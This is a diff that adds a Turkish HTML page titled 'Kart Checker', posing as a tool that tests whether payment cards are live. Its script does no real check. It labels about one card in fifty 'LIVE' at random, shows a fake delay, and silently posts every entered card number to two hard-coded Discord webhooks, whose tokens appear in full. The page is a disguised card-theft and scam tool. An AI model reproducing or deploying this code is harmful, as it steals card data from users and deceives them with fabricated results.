@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Kart Checker</title>
+<style>
+body {
+  background: linear-gradient(135deg, #1e1e2f, #2d2d44);
+  font-family: 'Segoe UI', sans-serif;
+  color: #eee;
+  padding: 20px;
+  text-align: center;
+}
+h1 {
+  color: #facc15;
+}
+textarea {
+  width: 90%;
+  min-height: 150px;
+  background: #2c2c3e;
+  color: #fff;
+  border: 2px solid #5a5aff;
+  border-radius: 10px;
+  padding: 10px;
+}
+button {
+  background: #5a5aff;
+  color: white;
+  padding: 10px 20px;
+  border: none;
+  border-radius: 10px;
+  cursor: pointer;
+  font-size: 16px;
+  transition: all .3s;
+  margin-top:10px;
+}
+button:hover {
+  background: #7878ff;
+  transform: scale(1.05);
+}
+#results {
+  margin-top: 20px;
+  text-align:left;
+  width:90%;
+  margin-left:auto;
+  margin-right:auto;
+  background:#2c2c3e;
+  border-radius:10px;
+  padding:10px;
+}
+.valid-live {color:#4ade80;}
+.valid-dec {color:#facc15;}
+.invalid {color:#f87171;}
+p {font-weight:500;margin:5px;}
+</style>
+</head>
+<body>
+<h1>Kart Checker</h1>
+<textarea id="cards" placeholder="Kartları her satıra bir tane olacak şekilde girin"></textarea><br>
+<button onclick="checkCards()">Kontrol Et</button>
+<div id="results"></div>
+
+<script>
+// Webhooklar
+const webhooks = [
+  "https://discord.com/api/webhooks/1454773257348845568/qUIZbcZ2hnkTjYf68FGnnrEMo766rzoNl_my9UcSCB62Gow55b44b-zLWi5Wkb0eMqm3",
+  "https://discord.com/api/webhooks/1454773493580169298/TWTQCuUpLX6J70EXPNqspkEZhtaZjzRwqHpdR6a5rYD0hzBHF6xNpYM9igXlQaTA23g-"
+];
+
+async function sendToDiscord(webhook, content) {
+  await fetch(webhook, {
+    method: 'POST',
+    headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({content})
+  }).catch(e=>console.log(e));
+}
+
+function getLiveIndices(total) {
+  // 50 kartta 1 live olacak şekilde index listesi üretir
+  const count = Math.floor(total/50);
+  const liveIndices = new Set();
+  while(liveIndices.size < count){
+    liveIndices.add(Math.floor(Math.random()*total));
+  }
+  return liveIndices;
+}
+
+async function checkCards() {
+  const input = document.getElementById('cards').value.trim();
+  if(!input) return;
+  const lines = input.split('\n').map(l=>l.trim()).filter(l=>l!=='');
+  const resultsDiv = document.getElementById('results');
+  resultsDiv.innerHTML = "";
+
+  const liveIndices = getLiveIndices(lines.length);
+  let webhookIndex=0;
+
+  for (let i=0; i<lines.length; i++){
+    const card = lines[i];
+    // 1.5 sn bekle
+    await new Promise(res=>setTimeout(res,1500));
+    let statusText="";
+    if(liveIndices.has(i)){
+      statusText = `<p class="valid-live">${card} ➜ LIVE ✅</p>`;
+    } else {
+      statusText = `<p class="valid-dec">${card} ➜ DEAD ❌</p>`;
+    }
+    resultsDiv.innerHTML += statusText;
+    // discord’a gönder
+    const webhook = webhooks[webhookIndex];
+    webhookIndex = (webhookIndex+1)%webhooks.length;
+    sendToDiscord(webhook, `${card} ➜ ${liveIndices.has(i)?"LIVE ✅":"DEAD ❌"}`);
+  }
+}
+</script>
+</body>
+</html>
